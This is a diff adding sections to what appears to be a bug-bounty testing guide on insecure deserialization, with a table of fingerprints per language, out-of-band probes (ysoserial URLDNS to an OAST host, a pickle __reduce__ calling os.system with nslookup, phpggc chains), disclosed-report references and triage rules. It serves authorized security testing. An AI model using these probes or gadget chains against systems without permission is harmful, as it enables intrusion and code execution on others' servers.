@@ -209,6 +209,37 @@ java -jar ysoserial.jar URLDNS "http://$(interactsh-client -json | jq -r .host)"
 
 Confirm the sink with a callback (`URLDNS` / interactsh OAST) before firing a command-exec chain, and match the chain to the fingerprinted library version — the wrong chain just adds noise.
 
+## Probe → signal (quick)
+
+| Where | Fingerprint | Safe probe | Signal |
+|---|---|---|---|
+| Java | `rO0AB` (base64) / `ac ed 00 05` bytes in cookies, params, bodies; `application/x-java-serialized-object` | `ysoserial URLDNS http://<id>.oast` | DNS callback — deserialization proven without code execution |
+| .NET | `AAEAAAD/////` (BinaryFormatter), `__VIEWSTATE`, `"$type":` in JSON (Json.NET `TypeNameHandling`) | ysoserial.net `ObjectDataProvider` with `nslookup` (off-target generation) / `badsecrets` for ViewState | callback |
+| PHP | `O:8:"stdClass":` / `a:2:{` in cookies/params; `phar://` reachable file ops | `phpggc` chain for the framework with a DNS/sleep command | callback / delay |
+| Python | base64 pickle (`gASV`), `yaml.load` on input, `jsonpickle` | pickle `__reduce__` calling `os.system('nslookup ...')` | callback |
+| Ruby | `BAhb` (Marshal base64), YAML | universal gadget for the Ruby version | callback |
+| Node | `node-serialize` `_$$ND_FUNC$$_` | IIFE with a DNS lookup | callback |
+
+Chain selection and adaptation: `exploitation/deserialization_gadgets`.
+
+## Real-world patterns
+
+`search_disclosed_reports(query="deserialization <language>", vuln_class="deserialization")`:
+
+- Automattic #403083 — Phar deserialization in WooCommerce's CSV importer.
+- RubyGems #274990 — remote code execution on rubygems.org ($1,500).
+- Liberapay #2467232 — unsafe YAML load leading to RCE.
+- Apache Tomcat CVE-2025-24813 (Internet Bug Bounty #3031518) — partial PUT + session deserialization.
+
+## Proof standard (Baz)
+
+- Out-of-band proof first (URLDNS/DNS callback with a unique token), then — only if the program permits — one harmless command marker.
+
+## Triage reality
+
+- A serialized blob alone is not a finding; signed/encrypted blobs you can't forge are not exploitable without the key.
+- Proven deserialization of attacker data is high; RCE is critical.
+
 ## Summary
 
 Treat every deserialization of untrusted data as critical. Safe patterns use JSON schema validation without type polymorphism, `yaml.safe_load`, signed encrypted tokens, or no custom serialization at all. Prove impact with callback or bounded execution — not just error stack traces.
